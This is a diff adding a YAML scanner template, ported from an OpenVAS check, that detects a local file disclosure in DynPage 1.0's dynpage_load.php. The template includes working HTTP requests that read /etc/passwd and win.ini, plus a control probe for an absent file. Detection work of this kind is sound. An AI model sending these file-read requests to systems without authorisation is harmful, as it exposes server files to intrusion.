@@ -1,0 +1,117 @@
+# DynPage 1.0 — local file disclosure through content/dynpage_load.php (no CVE)
+#
+# content/dynpage_load.php?file=/etc/passwd returns the named file, so local files are output.
+#
+# Detection (QoD 75, category file-read): index.php in /dynpage, /cms or the web root must be a DynPage page
+# ("<title>DynPage V" or ">www.dynpage.net<"). A verbatim HTTP/1.0 GET then asks for dynpage_load.php with
+# file=/etc/passwd (or /windows/win.ini) and the reply must hold root:...:0:0 (or [fonts]). Control: the same request
+# for an absent file must NOT, so a server that answers every request with a file is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2010/gb_dynpage_43018.nasl (GPL-2.0-only).
+# Improvement: absent-file control request.
+uid: 439d4889-47eb-4321-8a45-ebeac62e98df
+name: "DynPage dynpage_load.php local file disclosure"
+description: |
+  The content/dynpage_load.php script of DynPage 1.0 returns the file named in the file request parameter without
+  restricting it, so a remote attacker can read local files of the server.
+
+  The test checks that index.php is a DynPage page, requests dynpage_load.php with a file parameter naming
+  /etc/passwd (or win.ini) and reports the server when the file content comes back, while the same request for an
+  absent file returns none. Only a world-readable file is read; nothing is changed on the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [dynpage, cms, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "noctis-absent-" + rand_hex(5) }
+    store_as: g
+
+  - id: init-h
+    action: set_var
+    var_name: h
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/dynpage", "/cms", ""]
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-w
+    action: set_var
+    var_name: w
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: h
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/content/dynpage_load.php?file=/etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && h.banner.starts_with(\"HTTP/1.\") && (h.banner.contains(\"<title>DynPage V\") || h.banner.contains(\">www.dynpage.net<\"))"
+    timeout_secs: 10
+    store_as: p
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/content/dynpage_load.php?file=/windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && !(type_of(p.banner) == \"string\" && egrep(\"root:[^:]*:0:0\", p.banner) != \"\")"
+    timeout_secs: 10
+    store_as: w
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/content/dynpage_load.php?file=/etc/{{g.ab}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let wb = if type_of(w.banner) == "string" { w.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let pre = "root:[^:]*:0:0";
+      let hit_p = pb.starts_with("HTTP/1.") && egrep(pre, pb) != "";
+      let hit_w = wb.starts_with("HTTP/1.") && wb.contains("[fonts]");
+      let ctl_dirty = egrep(pre, cb) != "" || cb.contains("[fonts]");
+      #{ hit: (hit_p || hit_w) && c.connected == true && !ctl_dirty, file: if hit_p { "/etc/passwd" } else { "win.ini" } }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "DynPage dynpage_load.php local file disclosure"
+        description: "content/dynpage_load.php returned a local file selected through the file parameter, while the same request for an absent file returned none."
+        remediation: "Remove or update DynPage so that the file parameter of dynpage_load.php is restricted to the content directory."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/content/dynpage_load.php?file=<path of {{res.file}}> returned the file content"
+      stop: true
